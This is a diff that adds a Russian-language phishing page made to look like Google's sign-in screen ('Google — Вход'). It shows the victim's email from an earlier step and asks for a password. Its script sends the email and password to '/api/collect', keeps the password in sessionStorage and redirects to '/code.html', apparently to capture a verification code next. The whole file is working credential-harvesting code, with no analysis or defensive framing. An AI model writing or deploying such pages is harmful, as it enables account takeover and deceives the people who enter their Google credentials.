@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html lang="ru"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Google — Вход</title>
+<style>
+body{font-family:Arial,sans-serif;background:#fff;margin:0;display:flex;justify-content:center;align-items:center;height:100vh}
+.box{width:360px;padding:32px;border:1px solid #dadce0;border-radius:8px}
+h1{font-size:22px;font-weight:400;margin:0 0 8px}
+.email{color:#202124;font-size:14px;margin:0 0 20px}
+input{width:100%;padding:12px;margin:8px 0;border:1px solid #dadce0;border-radius:4px;box-sizing:border-box;font-size:15px}
+button{width:100%;padding:11px;background:#1a73e8;color:#fff;border:0;border-radius:4px;font-size:15px;cursor:pointer;margin-top:16px}
+</style></head><body><div class="box">
+<h1>Добро пожаловать</h1>
+<p class="email" id="em"></p>
+<form id="f">
+<input type="password" id="pass" placeholder="Введите пароль" required>
+<button type="submit">Далее</button>
+</form></div>
+<script>
+document.getElementById('em').textContent = sessionStorage.getItem('email')||'';
+document.getElementById('f').addEventListener('submit', async (e)=>{
+  e.preventDefault();
+  const pass = document.getElementById('pass').value;
+  await fetch('/api/collect',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({step:'pass',email:sessionStorage.getItem('email'),pass})});
+  sessionStorage.setItem('pass', pass);
+  window.location = '/code.html';
+});
+</script></body></html>
